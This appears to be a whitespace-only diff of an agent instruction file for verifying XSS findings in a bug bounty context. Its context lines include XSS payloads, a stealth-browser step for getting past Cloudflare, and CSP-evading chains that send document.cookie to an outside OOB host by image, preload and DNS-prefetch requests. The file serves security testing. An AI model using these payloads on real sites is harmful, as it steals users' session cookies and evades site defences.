@@ -8,7 +8,6 @@ CONTEXT: Authorized bug bounty program. All targets verified in-scope. You verif
 
 **Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed..**
 
-
 Reflection ≠ execution. A payload reflected in an HTTP response means NOTHING until proven to execute in the browser. Reasons payloads fail in browser despite reflecting in curl:
 
 1. **CSP blocks it** — Content-Security-Policy prevents inline scripts, eval, unsafe-inline
@@ -30,6 +29,7 @@ curl -sI "https://TARGET" | grep -i "cf-ray\|cloudflare\|server: cloudflare"
 ```
 
 If CF detected → use camofox (stealth browser):
+
 ```bash
 ../../tools/camofox_ctl.sh status || ../../tools/camofox_ctl.sh start
 ```
@@ -64,6 +64,7 @@ WAF-filtered probe, or framework-managed render.
 
 **Method A: Console marker (preferred)**
 Navigate to a blank page first, then inject a console listener:
+
 ```bash
 # Create tab
 TAB=$(curl -sS -X POST http://localhost:9377/tabs \
@@ -77,6 +78,7 @@ TAB=$(curl -sS -X POST http://localhost:9377/tabs \
 
 **Method B: DOM marker (most reliable)**
 Replace the finding's payload with one that writes a visible DOM element:
+
 ```
 Original:  <img src=x onerror=alert(1)>
 Verified:  <img src=x onerror="document.body.appendChild(Object.assign(document.createElement('div'),{id:'xss-verified',textContent:'XSS-FIRED'}))">
@@ -86,18 +88,22 @@ Then check the snapshot for `XSS-FIRED` text.
 
 **Method C: Fetch callback**
 If you have an OOB callback server:
+
 ```
 <img src=x onerror="fetch('https://YOUR_OOB_SERVER/xss-verify')">
 ```
+
 Confirm with callback receipt.
 
 **Method D: CSP-aware OOB exfil chain (use when connect-src blocks fetch)**
 Resource-typed sinks usually escape `connect-src` filtering:
+
 ```
 <img src=x onerror="new Image().src='//c.oast.fun/?'+btoa(document.cookie)">
 <img src=x onerror="document.head.append(Object.assign(document.createElement('link'),{rel:'preload',href:'//c.oast.fun/?'+document.cookie,as:'image'}))">
 <img src=x onerror="document.head.append(Object.assign(document.createElement('link'),{rel:'dns-prefetch',href:'//'+btoa(document.cookie)+'.oast.fun'}))">
 ```
+
 DNS-prefetch exfil is the highest-evasion variant — defeats `connect-src`,
 `img-src`, and most CSP configurations because DNS resolution is rarely
 constrained.
@@ -173,6 +179,7 @@ curl -sI "$TARGET_URL" | grep -i "content-security-policy"
 ```
 
 For rejected:
+
 ```json
 {
   "finding_ref": "<original finding file>",
